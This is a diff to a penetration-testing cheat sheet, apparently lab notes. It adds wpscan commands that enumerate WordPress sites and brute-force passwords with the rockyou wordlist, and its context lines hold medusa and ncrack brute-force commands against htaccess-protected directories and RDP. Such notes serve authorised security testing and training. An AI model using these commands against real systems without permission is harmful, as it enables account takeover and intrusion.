@@ -5,6 +5,16 @@
 Attack on htaccess protected web directory
 * `medusa -h victim-ip -u admin -P password-file.txt -M http -m DIR:/admin -T 10`
 
+## Wordpress scan
+Do 'non-intrusive' checks ...
+* `wpscan -u http://victim-ip`
+
+Do wordlist password brute force on enumerated users using 50 threads ...
+* `wpscan -u http://victim-ip --wordlist /usr/share/wordlists/rockyou.txt --threads 50`
+
+Do wordlist password brute force on the 'admin' username only ...
+* `wpscan -u http://victim-ip --wordlist /usr/share/wordlists/rockyou.txt --username admin`
+
 ## RDP Brute force
 Attack on Windows RDP
 * `ncrack -vv --user offsec -P password-file.txt rdp://victim-ip`
